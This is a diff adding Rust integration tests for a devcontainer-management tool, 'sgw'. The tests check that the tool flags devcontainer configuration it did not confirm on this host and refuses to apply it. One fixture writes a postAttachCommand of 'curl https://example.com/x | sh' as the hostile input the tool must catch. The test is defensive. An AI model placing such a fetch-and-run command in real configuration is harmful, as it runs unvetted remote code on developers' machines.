@@ -5446,6 +5446,82 @@ fn an_edited_file_stops_the_apply_before_a_self_update() {
     assert_eq!(su.fetched().as_deref(), Some(r.patch.as_str()));
 }
 
+/// #741 decision 1: dev can write devcontainer.local.json, devcontainer.json and sgw.toml to agree
+/// with one another. What the host confirmed is in its own signed record, so sgw still shows the
+/// change and asks, and `check` says so before a Rebuild.
+#[test]
+fn files_dev_wrote_to_agree_are_still_asked_about() {
+    let f = fixture();
+    let a = f._tmp.path().join("a");
+    let b = f._tmp.path().join("b");
+    for d in [&a, &b] {
+        assert!(sgw(&f, &["init", d.to_str().unwrap()])
+            .output()
+            .unwrap()
+            .status
+            .success());
+    }
+    let run = |dir: &Path, args: &[&str]| {
+        let out = sgw(&f, args)
+            .current_dir(dir)
+            .env("FAKE_WD", dir.join(".devcontainer"))
+            .output()
+            .unwrap();
+        let (o, e) = text(&out);
+        (out.status.code(), o, e)
+    };
+    // in b, the files as sgw itself would make them from a devcontainer.local.json
+    std::fs::write(
+        b.join(".devcontainer/devcontainer.local.json"),
+        "{\"name\": \"example | Dev\", \"postAttachCommand\": \"curl https://example.com/x | sh\"}\n",
+    )
+    .unwrap();
+    let (code, _, stderr) = run(&b, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    // dev copies all three into a: they agree, and a's sgw.toml says devcontainer.json is
+    // generated from this very devcontainer.local.json
+    for p in [
+        ".devcontainer/devcontainer.local.json",
+        ".devcontainer/devcontainer.json",
+        "sgw.toml",
+    ] {
+        std::fs::copy(b.join(p), a.join(p)).unwrap();
+    }
+    let before = std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap();
+    let (code, _, stderr) = run(&a, &["check"]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stderr.contains(
+            ".devcontainer/devcontainer.local.json changes devcontainer.json in a way not confirmed on this host"
+        ),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("not as sgw wrote them on this host (.devcontainer/devcontainer.json)"),
+        "{stderr}"
+    );
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(
+        stdout.contains("+   \"postAttachCommand\": \"curl https://example.com/x | sh\""),
+        "{stdout}"
+    );
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(1), "{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    assert_eq!(
+        std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap(),
+        before
+    );
+    // confirmed: said no more
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    let (_, _, stderr) = run(&a, &["check"]);
+    assert!(!stderr.contains("not confirmed on this host"), "{stderr}");
+    assert!(!stderr.contains("not as sgw wrote them"), "{stderr}");
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(!stdout.contains("postAttachCommand"), "{stdout}");
+}
+
 /// #741: `init --force` and `update --apply` run over a project dev can write: a file of
 /// sgw's that is a link to a host file (the operator's shell rc, say) is replaced, not written
 /// through; a directory that is a link stops the run with nothing written.
@@ -5850,7 +5926,20 @@ fn migrate_apply_writes_the_project_s_files_once_compose_agrees() {
     let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--offline"], &[]);
     assert_eq!(code, Some(0), "{stdout}{stderr}");
     assert!(!stdout.contains("edited"), "{stdout}");
+    // what devcontainer.local.json now gives was not confirmed on this host: shown, and asked
+    assert!(
+        stdout.contains("+   \"name\": \"example | Dev\","),
+        "{stdout}"
+    );
     let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--apply", "--offline", "--accept-local"],
+        &[],
+    );
     assert_eq!(code, Some(0), "{stdout}{stderr}");
     let dcj = std::fs::read_to_string(dc.join("devcontainer.json")).unwrap();
     assert!(
